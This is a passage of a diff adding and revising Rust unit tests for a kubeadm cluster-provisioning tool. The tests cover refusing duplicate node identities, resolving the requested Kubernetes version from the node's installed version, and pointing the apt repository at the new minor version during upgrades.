+                ],
+            ),
+            (
+                "MAC",
+                vec![
+                    ("cp1".to_string(), ident("a", &["aa:00:00:00:00:09"], "u1")),
+                    ("cp2".to_string(), ident("b", &["aa:00:00:00:00:09"], "u2")),
+                ],
+            ),
+        ] {
+            let (_, verdict) = check_distinct_node_identities(&nodes);
+            let text = verdict
+                .expect_err("a shared identity must be refused")
+                .to_string();
+            assert!(
+                text.contains(what),
+                "the refusal must name the dimension that collided ({what}): {text}"
+            );
+            assert!(
+                text.contains("cp1") && text.contains("cp2"),
+                "and the nodes: {text}"
+            );
+        }
+    }
+
+    /// A set the engine CAN tell apart is accepted — the three distinct
+    /// libvirt UUIDs of a real 3+1 delonix cluster, measured on 2026-12-05.
+    #[test]
+    fn distinct_nodes_are_accepted_and_nothing_is_reported_unmeasured() {
+        let nodes = vec![
+            (
+                "cp1".to_string(),
+                ident(
+                    "cp1",
+                    &["52:54:00:00:00:01"],
+                    "9e8b2388-6f50-4509-aa53-4c848d479677",
+                ),
+            ),
+            (
+                "cp2".to_string(),
+                ident(
+                    "cp2",
+                    &["52:54:00:00:00:02"],
+                    "9d5b6044-c1e9-4b74-8c86-9b4887bcd070",
+                ),
+            ),
+            (
+                "w1".to_string(),
+                ident(
+                    "w1",
+                    &["52:54:00:00:00:03"],
+                    "f220df8d-47ab-445e-8ef3-f084c1c2c6f5",
+                ),
+            ),
+        ];
+        let (unmeasured, verdict) = check_distinct_node_identities(&nodes);
+        assert!(
+            verdict.is_ok(),
+            "{:?}",
+            verdict.err().map(|e| e.to_string())
+        );
+        assert!(unmeasured.is_empty(), "{unmeasured:?}");
+    }
+
+    /// «I could not measure this» is NOT «these two are the same».
+    ///
+    /// `product_uuid` is mode 0400 root-only, and a node that will not give it
+    /// up reports nothing. Two such nodes both report nothing — and reading
+    /// that as a shared value would refuse working clusters for a file
+    /// permission. It is reported as unverified instead, by name, because a
+    /// check that stays quiet about what it did not measure is trusted for a
+    /// guarantee it never gave.
+    #[test]
+    fn an_unmeasurable_identity_is_reported_not_treated_as_a_duplicate() {
+        let nodes = vec![
+            ("cp1".to_string(), ident("cp1", &["52:54:00:00:00:01"], "")),
+            ("w1".to_string(), ident("w1", &["52:54:00:00:00:02"], "")),
+        ];
+        let (unmeasured, verdict) = check_distinct_node_identities(&nodes);
+        assert!(
+            verdict.is_ok(),
+            "two unreadable uuids are not a duplicate: {:?}",
+            verdict.err().map(|e| e.to_string())
+        );
+        assert_eq!(
+            unmeasured,
+            vec![
+                "cp1: product_uuid".to_string(),
+                "w1: product_uuid".to_string()
+            ],
+            "and both must be named as unverified"
+        );
+        // A node with no physical interface at all is the same kind of gap.
+        let (gaps, ok) = check_distinct_node_identities(&[("x".to_string(), ident("x", &[], "u"))]);
+        assert!(ok.is_ok());
+        assert_eq!(gaps, vec!["x: MAC of a physical interface".to_string()]);
+    }
+
     // --- #799: the pod network of a multi-node kubeadm cluster ---------------
 
     fn host(ip: &str) -> HostSpec {
@@ -7051,22 +9136,99 @@ workers:
     /// every documented invocation of this path died at `kubeadm init`, after
     /// the VMs existed and the hosts were prepared.
     #[test]
-    fn a_minor_k8s_version_is_not_passed_to_kubeadm_as_a_version() {
-        // The shape that broke it. kubeadm answers «"v1.34" doesn't match
-        // patterns for neither semantic version nor labels».
-        assert_eq!(kubeadm_version_arg(Some("1.34")), None);
-        assert_eq!(kubeadm_version_arg(Some("1.36")), None);
-        // Omitted, not faked to `.0`: measured on the golden this was found
-        // with, the installed kubeadm is 1.34.12 and `preseed_k8s_images`
-        // cached v1.34.12 images. Asking for v1.34.0 would make kubeadm want
-        // images the node does not have.
-        assert_ne!(kubeadm_version_arg(Some("1.34")), Some("v1.34.0".into()));
-        // A full semver is the operator pinning a patch, and travels through.
+    fn a_minor_k8s_version_is_resolved_from_the_node_never_invented() {
+        // `v1.34` is still never passed: kubeadm answers «"v1.34" doesn't
+        // match patterns for neither semantic version nor labels».
+        assert_ne!(
+            kubeadm_version_arg(Some("1.34"), None),
+            Some("v1.34".into())
+        );
+        // Still never faked to `.0` — the original reason stands: on the
+        // golden this was first measured, kubeadm is 1.34.12 and
+        // `preseed_k8s_images` cached v1.34.12 images, so v1.34.0 would make
+        // kubeadm want images the node does not have.
+        assert_ne!(
+            kubeadm_version_arg(Some("1.34"), Some("1.34.12")),
+            Some("v1.34.0".into())
+        );
+        // What changed: the patch comes FROM THE NODE. The request used to
+        // resolve to `None` and reach kubeadm as nothing, which is how
+        // `spec.k8sVersion` became a field that changed no cluster.
         assert_eq!(
-            kubeadm_version_arg(Some("1.34.12")),
+            kubeadm_version_arg(Some("1.34"), Some("1.34.12")),
             Some("v1.34.12".into())
         );
-        assert_eq!(kubeadm_version_arg(None), None);
+        // A full semver is the operator pinning a patch, and travels through
+        // whatever the node has — that disagreement is the operator's to make.
+        assert_eq!(
+            kubeadm_version_arg(Some("1.34.12"), Some("1.34.9")),
+            Some("v1.34.12".into())
+        );
+        // Node unknown, or node on another minor: no number is invented, and
+        // the mismatch is refused by `check_requested_version_installed`
+        // before this is read.
+        assert_eq!(kubeadm_version_arg(Some("1.34"), None), None);
+        assert_eq!(kubeadm_version_arg(Some("1.34"), Some("1.37.1")), None);
+        // Nothing asked: kubeadm uses its own version, as before.
+        assert_eq!(kubeadm_version_arg(None, Some("1.37.1")), None);
+    }
+
+    /// The honest half of the `spec.k8sVersion` fix: a node that cannot
+    /// satisfy the request is refused BY NAME, with the version it actually
+    /// has in the message, instead of quietly bootstrapping that version.
+    #[test]
+    fn a_host_on_another_minor_is_refused_by_name() {
+        // Agreement at minor level is enough: the apt repo only exists at
+        // minor granularity, so the patch is whatever it publishes today.
+        assert!(check_requested_version_installed("cp1", Some("1.37"), Some("1.37.1")).is_ok());
+        assert!(check_requested_version_installed("cp1", Some("1.37.1"), Some("1.37.4")).is_ok());
+        // Nothing asked for: nothing to disagree with.
+        assert!(check_requested_version_installed("cp1", None, Some("1.37.1")).is_ok());
+        assert!(check_requested_version_installed("cp1", None, None).is_ok());
+
+        // The bug, as an assertion: 1.35 asked, 1.37 golden.
+        let e = check_requested_version_installed("w2", Some("1.35"), Some("1.37.1"))
+            .expect_err("a 1.37 node must not silently serve a 1.35 request");
+        let msg = e.to_string();
+        assert!(msg.contains("w2"), "{msg}");
+        assert!(msg.contains("1.35"), "{msg}");
+        assert!(msg.contains("1.37.1"), "{msg}");
+        // And it names both ways out, including the one the operator is most
+        // likely to want.
+        assert!(msg.contains("vm image build"), "{msg}");
+
+        // Unreadable version is "unknown", never "fine".
+        assert!(check_requested_version_installed("cp1", Some("1.37"), None).is_err());
+    }
+
+    /// B2: a MINOR upgrade has to move the apt repository, and a PATCH upgrade
+    /// inside the same minor must not touch it. Asserted on the recipe the
+    /// upgrade path runs, which is the same one `prepare_host` runs.
+    #[test]
+    fn a_minor_upgrade_targets_the_new_minors_repository() {
+        use super::super::k8s_recipes::k8s_repo_recipe;
+        // Target 1.38.0 — the repo recipe must want v1.38, and must NOT be
+        // satisfied by a host still pointing at v1.37.
+        let r = k8s_repo_recipe("1.38.0");
+        assert!(r.apply.contains("core:/stable:/v1.38/deb/"), "{}", r.apply);
+        assert!(r.check.contains("core:/stable:/v1.38/deb/"), "{}", r.check);
+        assert!(
+            !r.check.contains("v1.37"),
+            "the check must name the TARGET minor: {}",
+            r.check
+        );
+        // The check is `grep -qF` on the full fragment, so `v1.3` cannot match
+        // `v1.37` and the dots are not read as a regex.
+        assert!(r.check.contains("grep -qF"), "{}", r.check);
+        // And the apply has to be re-runnable: the keyring already exists on
+        // any node that ever had a repo configured, and `gpg --dearmor -o`
+        // refuses to overwrite without `--yes`.
+        assert!(r.apply.contains("--yes"), "{}", r.apply);
+        assert!(
+            r.apply.contains("mkdir -p -m 755 /etc/apt/keyrings"),
+            "{}",
+            r.apply
+        );
     }
 
     /// One resolver, two consumers, opposite shapes — the invariant #848 left
@@ -7086,12 +9248,18 @@ workers:
         );
         // …and kubeadm gets nothing, so it uses the version the golden
         // installed instead of a number the engine invented for it.
-        assert_eq!(kubeadm_version_arg(None), None);
+        assert_eq!(kubeadm_version_arg(None, Some("1.37.1")), None);
         // A patch version: the repo truncates (it only exists at minor level),
         // kubeadm keeps it whole. Same input, opposite shapes, one resolver.
         assert_eq!(k8s_repo_version("1.34.12"), "stable:/v1.34");
         assert_eq!(
-            kubeadm_version_arg(Some("1.34.12")),
+            kubeadm_version_arg(Some("1.34.12"), None),
+            Some("v1.34.12".into())
+        );
+        // And a minor-only request now reaches kubeadm too, resolved from the
+        // node — the third shape, which used to be silently dropped.
+        assert_eq!(
+            kubeadm_version_arg(Some("1.34"), Some("1.34.12")),
             Some("v1.34.12".into())
         );
     }
@@ -7101,7 +9269,7 @@ workers:
     #[test]
     fn the_generated_kubeadm_config_uses_the_same_resolution() {
         let etcd = ["https://10.0.1.1:2379".to_string()];
-        let resolved = kubeadm_version_arg(Some("1.34"));
+        let resolved = kubeadm_version_arg(Some("1.34"), Some("1.34.12"));
         let yaml = kubeadm_config::render_init_config(&kubeadm_config::InitConfig {
             k8s_version: resolved.as_deref(),
             control_plane_endpoint: "10.0.0.1:6443",
@@ -7112,9 +9280,20 @@ workers:
             kube_proxy: "iptables",
         })
         .expect("a config for external etcd");
-        // No `kubernetesVersion` at all, rather than an invalid one.
-        assert!(!yaml.contains("kubernetesVersion"), "{yaml}");
-        assert!(!yaml.contains("v1.34\n"), "{yaml}");
+        // REWRITTEN with the B1 fix. This test used to assert «no
+        // `kubernetesVersion` at all, rather than an invalid one», which was
+        // the right call while a minor-only request resolved to `None` — but
+        // it is also exactly the silence B1 is about: the generated config
+        // said nothing about the version the manifest had asked for.
+        //
+        // The two reasons the old assertions encoded both survive, as the two
+        // negatives below: never the bare minor (kubeadm refuses `v1.34`), and
+        // never an invented patch (`v1.34.0` would ask for images the golden
+        // does not have). What changed is that the THIRD option is no longer
+        // "say nothing" but "say what the node actually has".
+        assert!(yaml.contains("kubernetesVersion: v1.34.12"), "{yaml}");
+        assert!(!yaml.contains("kubernetesVersion: v1.34\n"), "{yaml}");
+        assert!(!yaml.contains("v1.34.0"), "{yaml}");
     }
 
     /// A CNI the engine does not know used to install nothing and say nothing.
